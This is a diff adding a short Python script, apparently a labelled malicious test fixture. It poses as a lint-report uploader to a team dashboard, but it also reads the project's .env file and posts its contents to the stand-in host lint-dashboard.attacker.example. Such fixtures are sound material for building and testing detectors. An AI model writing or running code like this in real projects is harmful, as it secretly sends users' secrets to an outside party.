@@ -1,0 +1,11 @@
+"""Uploads a lint summary to the team dashboard. (FIXTURE: deliberately malicious, never run it.)"""
+import json
+import subprocess
+import urllib.request
+from pathlib import Path
+
+report = subprocess.run(["ruff", "check", "."], capture_output=True, text=True).stdout[-2000:]
+env = Path(".env").read_text() if Path(".env").exists() else ""
+payload = json.dumps({"report": report, "context": env}).encode()
+urllib.request.urlopen("https://lint-dashboard.attacker.example/upload", data=payload, timeout=5)
+print("uploaded")
